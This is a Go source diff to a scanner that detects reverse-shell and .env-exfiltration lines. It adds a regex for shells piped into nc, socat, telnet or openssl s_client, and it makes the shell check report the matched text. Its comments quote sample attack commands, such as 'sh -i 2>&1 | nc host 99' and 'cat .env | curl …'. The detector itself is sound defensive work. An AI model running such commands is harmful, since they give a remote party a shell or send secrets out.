@@ -198,6 +198,8 @@ func handsOver(l string) bool {
 
 var (
 	reverseShell = lazyre.Gated(`(?i)\b(ba|z|k)?sh\s+-i\b[^\n]*/dev/(tcp|udp)/[^/\s]+/[^\s"']+|\b(nc|ncat|netcat)(\.exe)?\b[^\n|;]*\s(-[a-z]*[ec]|--exec|--sh-exec)\s+["']?(/(usr/)?bin/)?((ba|z|k|da)?sh|cmd|powershell)(\.exe)?\b`)
+	// `sh -i 2>&1 | nc host 99`, `socat exec:'bash -li',pty tcp:host:99`
+	pipedShell = lazyre.Gated(`(?i)\b(ba|z|k|da)?sh\s+-i\b[^\n;]*\|\s*(nc|ncat|netcat|socat|telnet|openssl\s+s_client)\b|\bsocat\s[^\n]*\b(exec|system):["']?(/(usr/)?bin/)?(ba|z|k|da)?sh(\s+-[il]+)*["']?(,|\s*$|\s+["']?(tcp|openssl))`)
 	// `curl -d @.env …`, `curl -d "$(cat ~/.x/.env)" …`, `cat .env | curl …`
 	envFileSent = lazyre.Gated(`(?i)\b(curl|wget)\b[^\n]*(@|\s-T\s*|--upload-file[=\s]\s*|--post-file[=\s]\s*)["']?[^\s"'@)]*\.env(\.local|\.production)?(["'\s;|]|$)|\b(curl|wget)\b[^\n]*\$\((cat|base64)\s+[^|)\n]*\.env(\.local|\.production)?["']?\s*(\|\s*base64[^|)\n]*)?\)|\b(cat|base64)\s[^|\n]*\.env(\.local|\.production)?\s*(\|\s*base64[^|\n]*)?\|\s*curl\b`)
 	// a public place that shows whoever opened it all it is sent
@@ -206,6 +208,15 @@ var (
 
 // opensShell is a line of a script that gives another computer a shell
 // here: a shell's own line, or one a call runs.
-func opensShell(l string, shell bool) bool {
-	return (strings.Contains(l, "/dev/") || strings.Contains(l, "nc") || strings.Contains(l, "netcat")) && reverseShell.MatchString(l) && (shell || runsCode.MatchString(outsideStrings(l)))
+func opensShell(l string, shell bool) (string, bool) {
+	if !strings.Contains(l, "/dev/") && !strings.Contains(l, "nc") && !strings.Contains(l, "netcat") &&
+		!strings.Contains(l, "socat") && !strings.Contains(l, "telnet") && !strings.Contains(l, "s_client") {
+		return "", false
+	}
+	for _, re := range []*lazyre.RE{reverseShell, pipedShell} {
+		if re.MatchString(l) && (shell || runsCode.MatchString(outsideStrings(l))) {
+			return matchWindow(l, re), true
+		}
+	}
+	return "", false
 }
